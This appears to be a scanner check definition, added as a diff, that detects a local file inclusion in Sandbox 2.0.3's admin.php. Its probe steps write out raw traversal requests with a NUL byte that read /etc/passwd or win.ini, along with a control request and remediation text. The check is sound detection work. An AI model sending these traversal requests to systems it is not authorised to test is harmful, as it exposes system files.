@@ -1,0 +1,119 @@
+# Sandbox 2.0.3 admin.php "a" parameter local file inclusion (no CVE)
+#
+# admin.php includes a file built from the "a" parameter; traversal plus a NUL byte reads arbitrary files.
+#
+# Detection (QoD 75), under /sandbox and the web root:
+#   1. index.php contains "Powered by Sandbox".
+#   2. The traversal request for etc/passwd (or windows/win.ini) returns the file (the NVT's check).
+#   3. Control: the same request for a file that cannot exist must not return it, so catch-all servers are not reported.
+# The raw request is sent verbatim (HTTP/1.0) because an HTTP client would normalise the ../ sequence.
+#
+# Ported from OpenVAS/Greenbone NASL 2010/gb_sandbox_41420.nasl (GPL-2.0-only)
+# (OID 1.3.6.1.4.1.25623.1.0.100707); improvement: nonexistent-file control, read-only proof.
+uid: a2b37cba-4080-4d55-a768-552d1c2aa384
+name: "Sandbox admin.php local file inclusion"
+description: |
+  The admin.php script of Sandbox 2.0.3 includes a file built from its a parameter without sanitising it, so a
+  traversal sequence ending in a NUL byte reads local files.
+
+  This check confirms the "Powered by Sandbox" page under /sandbox and the web root, then requests admin.php with a
+  traversal to /etc/passwd or windows/win.ini and reports the application when the reply holds the file. The same
+  request for a file that cannot exist must not return one. The requests only read.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [sandbox, lfi, php, traversal]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.securityfocus.com/bid/41420"
+  # OpenVAS/Greenbone NASL 2010/gb_sandbox_41420.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ ctl: "noctis" + rand_hex(6) }
+    store_as: g
+
+  - id: init-page
+    action: set_var
+    var_name: page
+    var_value: {status: 0, body: ""}
+    loop:
+      var: dir
+      over: ["/sandbox", ""]
+
+  - id: init-pw
+    action: set_var
+    var_name: pw
+    var_value: {connected: false, banner: ""}
+
+  - id: init-wi
+    action: set_var
+    var_name: wi
+    var_value: {connected: false, banner: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: ""}
+
+  - id: page
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/index.php"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: page
+
+  - id: probe-passwd
+    action: tcp_connect
+    port: "{{port}}"
+    condition: 'page.status == 200 && type_of(page.body) == "string" && stridx(page.body, "Powered by Sandbox") >= 0'
+    send: "GET {{dir}}/admin.php?a=../../../../../../../../../../../../../../etc/passwd%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    store_as: pw
+
+  - id: probe-winini
+    action: tcp_connect
+    port: "{{port}}"
+    condition: 'page.status == 200 && type_of(page.body) == "string" && stridx(page.body, "Powered by Sandbox") >= 0'
+    send: "GET {{dir}}/admin.php?a=../../../../../../../../../../../../../../windows/win.ini%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    store_as: wi
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    condition: 'pw.connected || wi.connected'
+    send: "GET {{dir}}/admin.php?a=../../../../../../../../../../../../../../etc/{{g.ctl}}%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    store_as: ctl
+
+  - id: check
+    action: script
+    code: |
+      let p = if type_of(pw.banner) == "string" { pw.banner } else { "" };
+      let w = if type_of(wi.banner) == "string" { wi.banner } else { "" };
+      let c = if type_of(ctl.banner) == "string" { ctl.banner } else { "" };
+      let hit = ereg("root:.*:0:[01]:", p) || ereg("(?i)\\[(fonts|extensions|mci extensions)\\]", w);
+      let bad = ereg("root:.*:0:[01]:", c) || ereg("(?i)\\[(fonts|extensions|mci extensions)\\]", c);
+      #{ ok: hit && ctl.connected && !bad }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "Sandbox admin.php local file inclusion"
+        description: "admin.php of Sandbox returned a local file for a traversal in the a parameter, while the same request for a file that does not exist did not."
+        remediation: "Upgrade Sandbox to a fixed release or remove admin.php from public access."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{dir}}/admin.php with a traversal in the a parameter returned a local file"
+      stop: true
